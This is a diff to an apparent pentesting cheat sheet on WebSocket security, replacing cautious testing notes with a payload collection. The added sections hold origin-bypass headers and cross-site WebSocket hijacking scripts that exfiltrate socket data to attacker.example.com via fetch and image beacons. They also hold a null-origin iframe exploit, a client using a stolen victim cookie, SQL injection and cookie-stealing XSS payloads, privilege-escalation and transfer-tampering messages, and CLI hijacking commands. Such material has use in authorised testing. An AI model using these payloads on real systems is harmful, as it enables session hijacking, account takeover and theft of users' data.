@@ -37,92 +37,231 @@ WebSockets establish a persistent bidirectional connection after an HTTP handsha
 
 <details open>
 
-<summary>Handshake and Browser Origin</summary>
+<summary>Handshake &amp; Origin Validation</summary>
 
-{% code title="Inspect the HTTP/1.1 upgrade" overflow="wrap" %}
-```http
-GET /socket HTTP/1.1
-Host: app.example
+{% code title="RFC 6455 client handshake" overflow="wrap" %}
+```text
+GET /chat HTTP/1.1
+Host: target.example.com
 Upgrade: websocket
 Connection: Upgrade
 Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
 Sec-WebSocket-Version: 13
-Origin: https://app.example
+Origin: https://target.example.com
 ```
 {% endcode %}
 
-A 101 response establishes the upgrade, not access to authenticated actions.
-
-{% code title="Open a browser socket from another origin" overflow="wrap" %}
-```javascript
-const ws = new WebSocket("wss://app.example/socket");
-ws.onopen = () => ws.send(JSON.stringify({action: "whoami"}));
-ws.onmessage = e => console.log(e.data);
-ws.onerror = console.log;
-```
-{% endcode %}
-
-Host the snippet on another origin. Cookie availability depends on browser policy and cookie scope.
-
-{% code title="Compare a command-line origin" overflow="wrap" %}
-```bash
-wscat -c 'wss://app.example/socket' -o 'https://other.example'
-```
-{% endcode %}
-
-A CLI can forge an Origin header, unlike browser JavaScript; browser proof remains necessary for cross-site hijacking.
-
-</details>
-
-<details open>
-
-<summary>Message-Level Boundaries</summary>
-
-{% code title="Request another test object's data" overflow="wrap" %}
-```json
-{"action":"readDocument","id":"DOCUMENT_B"}
-```
-{% endcode %}
-
-Use account A's connection and account B's test document to check per-message authorization.
-
-{% code title="Probe a message string sink" overflow="wrap" %}
-```json
-{"action":"setNickname","value":"<svg onload=alert('ws-marker')>"}
-```
-{% endcode %}
-
-Execution depends on how recipients render the message; JSON content is not itself executable.
-
-{% code title="Compare pre-authentication actions" overflow="wrap" %}
-```json
-{"action":"whoami"}
-```
-{% endcode %}
-
-Send before the expected authentication exchange and compare accessible actions.
-
-</details>
-
-<details open>
-
-<summary>Connection Lifecycle</summary>
-
-{% code title="Compare an expired session" overflow="wrap" %}
+{% code title="Origin allowlist test" overflow="wrap" %}
 ```text
-Open socket -> log out in another tab -> request whoami on existing socket
+Origin: https://attacker.example.com
 ```
 {% endcode %}
 
-Determine whether logout revokes established connections and their privileges.
-
-{% code title="Inspect subprotocol requirements" overflow="wrap" %}
-```javascript
-const ws = new WebSocket("wss://app.example/socket", ["chat.v1"]);
-ws.onopen = () => console.log(ws.protocol);
+{% code title="Origin regex / suffix bypass" overflow="wrap" %}
+```text
+Origin: https://target.example.com.attacker.example.com
 ```
 {% endcode %}
 
-Match supported subprotocols; a failed handshake may be a protocol mismatch rather than origin protection.
+{% code title="Origin substring bypass" overflow="wrap" %}
+```text
+Origin: https://eviltarget.example.com
+```
+{% endcode %}
+
+{% code title="Null/absent Origin handling" overflow="wrap" %}
+```text
+GET /chat HTTP/1.1
+Host: target.example.com
+Upgrade: websocket
+Connection: Upgrade
+Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+Sec-WebSocket-Version: 13
+```
+{% endcode %}
+
+{% code title="Sandboxed-iframe origin" overflow="wrap" %}
+```text
+Origin: null
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Cross-Site WebSocket Hijacking (CSWSH)</summary>
+
+{% code title="Cookie-authenticated WS, no Origin check" overflow="wrap" %}
+```text
+<script>
+  var ws = new WebSocket('wss://target.example.com/chat');
+  ws.onopen = function () { ws.send('READY'); };
+  ws.onmessage = function (e) {
+    fetch('https://attacker.example.com/exfil?d=' + encodeURIComponent(e.data));
+  };
+</script>
+```
+{% endcode %}
+
+{% code title="Data exfiltration via hijacked socket" overflow="wrap" %}
+```text
+<script>
+  var ws = new WebSocket('wss://target.example.com/chat');
+  ws.onopen = function () {
+    ws.send(JSON.stringify({action:'getChatHistory'}));
+  };
+  ws.onmessage = function (e) {
+    new Image().src = 'https://attacker.example.com/c?d=' + btoa(e.data);
+  };
+</script>
+```
+{% endcode %}
+
+{% code title="Node.js ws library" overflow="wrap" %}
+```text
+const WebSocket = require('ws');
+const ws = new WebSocket('wss://target.example.com/chat', {
+  headers: { Cookie: 'session=VICTIM_SESSION_COOKIE', Origin: 'https://attacker.example.com' }
+});
+ws.on('open', () => ws.send('{"action":"whoami"}'));
+ws.on('message', d => console.log('RECV:', d.toString()));
+```
+{% endcode %}
+
+{% code title="Origin: null exploitation" overflow="wrap" %}
+```text
+<iframe sandbox="allow-scripts" srcdoc="&lt;script&gt;new WebSocket('wss://target.example.com/chat').onmessage=e=&gt;top.postMessage(e.data,'*')&lt;/script&gt;"></iframe>
+```
+{% endcode %}
+
+{% code title="Token-in-query auth" overflow="wrap" %}
+```text
+<script>
+  var ws = new WebSocket('wss://target.example.com/chat?token=' + (new URLSearchParams(location.search)).get('t'));
+  ws.onmessage = e => fetch('//attacker.example.com/x?d=' + encodeURIComponent(e.data));
+</script>
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Authentication &amp; Message Injection</summary>
+
+{% code title="SQLi via WS message body" overflow="wrap" %}
+```text
+{"action":"auth","token":"' OR '1'='1"}
+```
+{% endcode %}
+
+{% code title="DOM XSS via broadcast message" overflow="wrap" %}
+```text
+{"action":"setUser","username":"<img src=x onerror=alert(document.cookie)>"}
+```
+{% endcode %}
+
+{% code title="Authorization test (IDOR)" overflow="wrap" %}
+```text
+{"action":"getProfile","userId":1337}
+```
+{% endcode %}
+
+{% code title="Per-message authZ / privesc" overflow="wrap" %}
+```text
+{"action":"admin.deleteUser","userId":42}
+```
+{% endcode %}
+
+{% code title="Auth bypass over WS" overflow="wrap" %}
+```text
+{"username":"admin","password":"' OR 1=1-- -","action":"login"}
+```
+{% endcode %}
+
+{% code title="Pub/sub channel authorization" overflow="wrap" %}
+```text
+{"action":"subscribe","channel":"../admin/notifications"}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Message Tampering &amp; Protocol Abuse</summary>
+
+{% code title="Business-logic tampering" overflow="wrap" %}
+```text
+{"action":"transfer","from":"victim","to":"attacker","amount":0.01}
+```
+{% endcode %}
+
+{% code title="Mass-assignment / price tampering" overflow="wrap" %}
+```text
+{"action":"updateCart","itemId":99,"price":0.00}
+```
+{% endcode %}
+
+{% code title="Format-string / fuzzing" overflow="wrap" %}
+```text
+{"action":"message","text":"%n%n%n%s%s%s"}
+```
+{% endcode %}
+
+{% code title="SSTI via WS message" overflow="wrap" %}
+```text
+{"action":"render","template":"${7*7}"}
+```
+{% endcode %}
+
+{% code title="DoS / missing size limits" overflow="wrap" %}
+```text
+AAAAAAAAAA...(large payload, e.g. 10MB single frame)
+```
+{% endcode %}
+
+{% code title="Protocol conformance fuzzing" overflow="wrap" %}
+```text
+{"action":"ping","data":"\ud800"}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Tooling — wscat &amp; Burp Suite</summary>
+
+{% code title="wscat interactive client" overflow="wrap" %}
+```text
+wscat -c wss://target.example.com/chat -H "Origin: https://attacker.example.com" -H "Cookie: session=VICTIM_SESSION"
+```
+{% endcode %}
+
+{% code title="wscat scripted single message" overflow="wrap" %}
+```text
+wscat -c wss://target.example.com/chat --no-check -x '{"action":"whoami"}'
+```
+{% endcode %}
+
+{% code title="websocat CLI" overflow="wrap" %}
+```text
+websocat -H='Origin: https://attacker.example.com' wss://target.example.com/chat
+```
+{% endcode %}
+
+{% code title="Burp Suite WebSocket Repeater" overflow="wrap" %}
+```text
+Proxy > WebSockets history  →  right-click frame  →  Send to Repeater  →  edit JSON  →  Send
+```
+{% endcode %}
+
+{% code title="Burp live frame interception" overflow="wrap" %}
+```text
+Proxy > Options > Intercept WebSocket messages (client-to-server / server-to-client)
+```
+{% endcode %}
 
 </details>
